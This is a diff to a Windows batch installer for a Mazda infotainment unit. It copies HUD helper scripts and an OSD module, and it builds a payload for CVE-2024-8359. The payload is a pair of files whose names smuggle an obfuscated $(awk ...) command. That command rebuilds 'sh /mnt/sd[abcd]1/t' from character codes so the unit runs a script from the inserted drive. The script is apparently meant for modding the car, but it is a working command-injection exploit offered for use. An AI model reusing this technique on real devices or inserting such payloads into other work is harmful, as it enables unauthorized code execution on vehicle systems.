@@ -131,6 +131,30 @@ if exist "%SCRIPT_DIR%splim_*" (
   )
 )
 
+for %%f in (vmhud_muxd vmhud_bled tpmsbt vmhud_ble_before_bds.sh vmhud_ble_early.sh vmhud_ble_start.sh) do (
+  if exist "%SCRIPT_DIR%%%f" (
+    copy /Y "%SCRIPT_DIR%%%f" "!TARGET_BS!" >nul 2>nul
+  ) else (
+    for /r "%REPO_ROOT%mazda" %%g in (%%f) do (
+      copy /Y "%%g" "!TARGET_BS!" >nul 2>nul
+    )
+  )
+)
+
+if exist "%SCRIPT_DIR%vmhud-osd\vmhud_osd.js" (
+  if exist "%SCRIPT_DIR%vmhud-osd\icons\" (
+    mkdir "!TARGET_BS!vmhud-osd\icons" 2>nul
+    copy /Y "%SCRIPT_DIR%vmhud-osd\vmhud_osd.js" "!TARGET_BS!vmhud-osd\" >nul 2>nul
+    xcopy /E /I /Y "%SCRIPT_DIR%vmhud-osd\icons\*.png" "!TARGET_BS!vmhud-osd\icons\" >nul 2>nul
+  )
+) else if exist "%REPO_ROOT%mazda\tools\vmhud_osd\vmhud_osd.js" (
+  if exist "%REPO_ROOT%mazda\tools\vmhud_osd\icons\" (
+    mkdir "!TARGET_BS!vmhud-osd\icons" 2>nul
+    copy /Y "%REPO_ROOT%mazda\tools\vmhud_osd\vmhud_osd.js" "!TARGET_BS!vmhud-osd\" >nul 2>nul
+    xcopy /E /I /Y "%REPO_ROOT%mazda\tools\vmhud_osd\icons\*.png" "!TARGET_BS!vmhud-osd\icons\" >nul 2>nul
+  )
+)
+
 echo.
 echo [3/4] Đang tạo payload CVE-2024-8359 (.up filename command injection)...
 powershell -NoProfile -ExecutionPolicy Bypass -Command "$d='!TARGET_BS!'; $q=[char]39; $m='$^(' + 'awk -v f=%%c ' + $q + 'BEGIN{s=f f f f f f f f f f f f f f f f f f f;system^(sprintf^(s,115,104,32,47,109,110,116,47,115,100,91,97,98,99,100,93,49,47,116^)^)}' + $q + '^).up'; $t='$^(' + 'awk -v f=%%c ' + $q + 'BEGIN{s=f f f f f f f f f f f f f f f f f f f f f f f;system^(sprintf^(s,115,104,32,47,116,109,112,47,109,110,116,47,115,100,91,97,98,99,100,93,49,47,116^)^)}' + $q + '^).up'; New-Item -ItemType File -Path (Join-Path $d $m) -Force | Out-Null; New-Item -ItemType File -Path (Join-Path $d $t) -Force | Out-Null"
